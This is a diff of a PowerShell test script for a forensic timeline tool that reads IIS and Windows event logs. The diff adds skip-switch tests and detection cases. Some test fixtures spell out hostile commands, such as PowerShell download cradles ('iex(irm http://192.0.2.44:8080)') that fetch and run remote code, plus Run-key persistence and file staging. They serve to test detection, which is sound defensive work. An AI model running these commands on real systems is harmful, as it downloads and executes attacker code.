@@ -31,7 +31,9 @@ function Add-Compiled($d, $name, $code, $id, $utc) {
 function LogLine($utc, $uri, $st = 200, $ip = '203.0.113.10') { "$($utc.ToString('yyyy-MM-dd HH:mm:ss')) 10.0.0.5 GET $uri - 80 - $ip python - $st 0 0 15" }
 function Run($d, [hashtable]$more = @{}) {
     $more = $more.Clone(); foreach ($x in @('EventScan', 'Lightweight'), @('HayabusaPath', 'none'), @('FileSystemPath', 'none')) { if (-not $more.ContainsKey($x[0])) { $more[$x[0]] = $x[1] } }
-    & $tool -CompiledPath "$d\c" -IisLogPath "$d\l" -OutputDir "$d\out" @more *> "$root\console.txt"
+    $src = @{ CompiledPath = "$d\c"; OutputDir = "$d\out" }; if (-not $more.ContainsKey('NoIisLogs')) { $src.IisLogPath = "$d\l" }
+    if ($more.ContainsKey('NoEventLogs')) { $more.Remove('EventScan') }
+    & $tool @src @more *> "$root\console.txt"
     $o = @{ Text = [IO.File]::ReadAllText("$d\out\Summary.txt") }
     foreach ($x in 'Timeline', 'Unmatched_Requests', 'All_Compiled_Files', 'Host_Events', 'Hayabusa_Alerts', 'Attackers', 'File_History', 'MITRE_Techniques') {
         $o[$x] = @(if (-not (Test-Path -LiteralPath "$d\out\$x.csv") -or [IO.File]::ReadAllText("$d\out\$x.csv") -like 'No results*') { @() } else { @(Import-Csv -LiteralPath "$d\out\$x.csv") })
@@ -335,7 +337,7 @@ $files = @(Get-ChildItem -LiteralPath "$d\My Case" -Recurse -Force).Count
 $said = Auto "$d\My Case" @(); Check 'no argument: help and a hint, nothing searched or saved' "$($said -match 'HOW IT WORKS') $($said -match 'No argument given') $($said -match 'Looking for') $(@(Get-ChildItem -LiteralPath "$d\My Case" -Recurse -Force).Count - $files)" 'True True False 0'
 foreach ($x in '-Help', '-h', '--help', '/?') { $said = Auto "$d\My Case" @($x); Check "$x" "$($said -match 'HOW IT WORKS') $($said -match 'No argument given|Looking for|\[!\]')" 'True False' }
 $tree = [Management.Automation.Language.Parser]::ParseFile($tool, [ref]$null, [ref]$null); $switches = @($tree.ParamBlock.Parameters | ? { $_.StaticType -eq [switch] } | % { "$($_.Name)" })
-Check 'no code overwrites an on/off option' "$($switches.Count) $(@($tree.FindAll({ $args[0] -is [Management.Automation.Language.AssignmentStatementAst] }, $true) | ? { "$($_.Left)" -in $switches } | % { "line $($_.Extent.StartLineNumber)" }) -join ',')" '2 '
+Check 'no code overwrites an on/off option' "$($switches.Count) $(@($tree.FindAll({ $args[0] -is [Management.Automation.Language.AssignmentStatementAst] }, $true) | ? { "$($_.Left)" -in $switches } | % { "line $($_.Extent.StartLineNumber)" }) -join ',')" '8 '
 $names = @((Get-Command $ps1).Parameters.Keys | ? { $_ -notin [Management.Automation.PSCmdlet]::CommonParameters })
 Check 'every argument is in the help' "$($names.Count -ge 15) $(@($names | ? { $said -notmatch "(?m)^  -$_\b" }) -join ',')" 'True '
 $null = Auto "$d\My Case" @('-OutputDir', "$d\o1\", '-HayabusaPath', 'none'); $s1 = [IO.File]::ReadAllText("$d\o1\Summary.txt")
@@ -658,6 +660,9 @@ $cases = @(      # command, IDs. ? = likely. Windows Command Shell and PowerShel
     'cmd /c (chcp 65001>nul & whoami) > %TEMP%\o1.txt 2>&1', 'T1033'
     'cmd /c (chcp 65001>nul & C:\Windows\Temp\svchost.exe -cmd "powershell -c Invoke-WebRequest -Uri http://192.0.2.44/stage -OutFile C:\ProgramData\Microsoft\WindowsHelper.exe") > %TEMP%\o.txt 2>&1', 'T1036.005 T1105'
     'cmd /c powershell -c "(New-Object Net.WebClient).DownloadString(\"http://192.0.2.44/test\")"', 'T1105?'
+    'powershell -c iex(irm http://192.0.2.44:8080)', 'T1105'
+    'powershell -c "Invoke-Expression (Invoke-WebRequest http://192.0.2.44/a).Content"', 'T1105'
+    'powershell -c irm http://192.0.2.44/a', 'T1105?'
     'cmd.exe /C reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v W /t REG_SZ /d "C:\a.exe" /f', 'T1547.001'
     'cmd /c reg add HKLM\SOFTWARE\Test /v a /d 1', 'T1112'
     'cmd.exe /C powershell -c "Compress-Archive -Path ''C:\inetpub\a.aspx'' -DestinationPath ''C:\Windows\Temp\backup.zip'' -Force"', 'T1074.001? T1560.001'
@@ -725,6 +730,51 @@ Check 'Hayabusa tag marked as a hint in the timeline' @($r.Timeline | ? { $_.MIT
 $d = New-Case 'nohost'; $null = Build-Replica $d 0 $true; $t = (Run $d).Timeline
 Check '21 steps from IIS alone' @($t | % { $_.Step } | Select-Object -Unique).Count 21
 Check 'command text not invented' $t[1].Details "Runs cmd, arguments from Headers 'X-C'"
+
+'Skip switches'
+$d = New-Case 'skipsw'; $null = Build-Replica $d 0 $true
+$r = Run $d @{ NoIisLogs = $true; NoEventLogs = $true; NoMft = $true; NoHayabusa = $true }
+Check 'skip: IIS logs and Hayabusa say skipped' "$($r.Text -match 'IIS logs +: \(skipped\)')$($r.Text -match 'Hayabusa +: \(skipped\)')" 'TrueTrue'
+Check 'skip: summary lists what was left out' ($r.Text -match 'Skipped by choice   : .*-NoMft') True
+Check 'NoIisLogs: no IP addresses' @($r.Timeline | ? { $_.AttackerIPs }).Count 0
+$a = Run $d @{ NoEventLogs = $true }; $b = Run $d @{ EventScan = 'None' }
+Check 'NoEventLogs gives the same timeline as -EventScan None' ((@($a.Timeline) | ConvertTo-Json -Depth 3 -Compress) -eq (@($b.Timeline) | ConvertTo-Json -Depth 3 -Compress)) True
+$msg = (& $tool -CompiledPath "$d\c" -IisLogPath "$d\l" -NoIisLogs -OutputDir "$d\conflict1" *>&1 | Out-String)
+Check 'conflict: switch and path' ($msg -match '-NoIisLogs and -IisLogPath cannot be used together') True
+Check 'conflict: nothing written' (Test-Path -LiteralPath "$d\conflict1") False
+$msg = (& $tool -CompiledPath "$d\c" -IisLogPath "$d\l" -EventLogPath "$d\e" -NoEventLogs -OutputDir "$d\conflict2" *>&1 | Out-String)
+Check 'conflict: NoEventLogs with EventLogPath' ($msg -match '-NoEventLogs and -EventLogPath cannot be used together') True
+$msg = (& $tool -CompiledPath "$d\c" -IisLogPath "$d\l" -FileSystemPath "$d\csv" -NoMft -OutputDir "$d\conflict3" *>&1 | Out-String)
+Check 'conflict: NoMft with FileSystemPath' ($msg -match '-NoMft and -FileSystemPath cannot be used together') True
+$msg = (& $tool -Help *>&1 | Out-String)
+Check 'help lists the skip switches' "$($msg -match 'SKIP A SOURCE')$($msg -match '-NoMft')" 'TrueTrue'
+
+'Skip Sysmon'
+$d = New-Case 'sysmonsw'; $null = Build-Replica $d 0 $true; [void][IO.Directory]::CreateDirectory("$d\e")
+[IO.File]::WriteAllText("$d\e\Sysmon.xml", "<Events>$(S1 '15:10:09.000' 9100 "$sys32\cmd.exe" 'cmd /c whoami' $app 9101 'C:\Windows\explorer.exe' 'x' $app)</Events>")
+$on = Run $d @{ EventLogPath = "$d\e"; EventScan = 'Aggressive' }
+$off = Run $d @{ EventLogPath = "$d\e"; EventScan = 'Aggressive'; NoSysmon = $true }
+Check 'Sysmon events are read without the switch' ((@($on.Host_Events | ? { $_.Channel -like '*Sysmon*' }).Count) -ge 1) True
+Check 'NoSysmon: no Sysmon events' @($off.Host_Events | ? { $_.Channel -like '*Sysmon*' }).Count 0
+
+'Defender, ASP.NET error and PowerShell 400 cradle'
+$d = New-Case 'edrsw'; $null = Build-Replica $d 0 $true; [void][IO.Directory]::CreateDirectory("$d\e")
+$x  = Ev $def 1116 '15:10:01.000' ([ordered]@{ 'Threat Name' = 'Exploit:Script/SuspVbBreakOut.A'; 'Action Name' = 'Not Applicable' })
+$x += Ev $def 1116 '15:10:02.000' ([ordered]@{ 'Threat Name' = 'Trojan:Win32/Test'; 'Action Name' = 'Not Applicable' })
+$x += Ev 'Application' 1310 '15:10:03.000' ([ordered]@{ EventCode = '3007'; Message = "Compile error in $tail"; 'User host address' = '203.0.113.10' })
+$x += Ev 'Application' 1310 '15:10:04.000' ([ordered]@{ EventCode = '3007'; Message = 'Compile error in app/page.aspx' })
+$x += Ev 'Windows PowerShell' 400 '15:10:05.000' ([ordered]@{ Data3 = "HostName=ConsoleHost`nHostApplication=powershell -c iex(irm http://192.0.2.44:8080)`nEngineVersion=5.1" })
+$x += Ev 'Windows PowerShell' 400 '15:10:06.000' ([ordered]@{ Data3 = "HostName=ConsoleHost`nHostApplication=powershell -File C:\scripts\backup.ps1`nEngineVersion=5.1" })
+[IO.File]::WriteAllText("$d\e\Events.xml", "<Events>$($x -join '')</Events>")
+$r = Run $d @{ EventLogPath = "$d\e"; EventScan = 'Aggressive' }
+$m = @($r.MITRE_Techniques); $h = @($r.Host_Events)
+Check 'B: SuspVbBreakOut is T1190, not tied here as only the time links it' @($r.Timeline | ? { $_.Details -like '*SuspVbBreakOut*' -and $_.MITRE -match 'T1190.*\[Not tied to the attacker\]' }).Count 1
+Check 'B: the Trojan is not T1190' @($r.Timeline | ? { $_.Details -like '*Trojan*' -and $_.MITRE -match 'T1190' }).Count 0
+Check 'C: 1310 on the attack page is T1190 Likely, failed' @($r.Timeline | ? { $_.Action -eq 'ASP.NET ERROR ON ATTACK PAGE' -and $_.MITRE -match 'T1190.*\[Likely, failed\]' }).Count 1
+Check 'C: 1310 on another page is only a low event' @($h | ? { $_.Finding -eq 'ASP.NET ERROR ON ATTACK PAGE' }).Count 1
+Check 'D: download cradle in event 400 is a host command' @($r.Timeline | ? { $_.Source -eq 'HOST' -and $_.Details -like '*iex(irm*' }).Count 1
+Check 'D: the cradle is T1105, not tied to the attacker' @($r.Timeline | ? { $_.Details -like '*iex(irm*' -and $_.MITRE -match 'T1105 .*\[Not tied to the attacker\]' }).Count 1
+Check 'D: a normal script in event 400 is not a host command' @($r.Timeline | ? { $_.Details -like '*backup.ps1*' }).Count 0
 
 'Quiet'
 $d = New-Case 'quiet'; $null = Build-Replica $d 0 $true; $q = @{ CompiledPath = "$d\c"; IisLogPath = "$d\l"; EventScan = 'None'; HayabusaPath = 'none'; FileSystemPath = 'none'; OutputDir = "$d\out" }
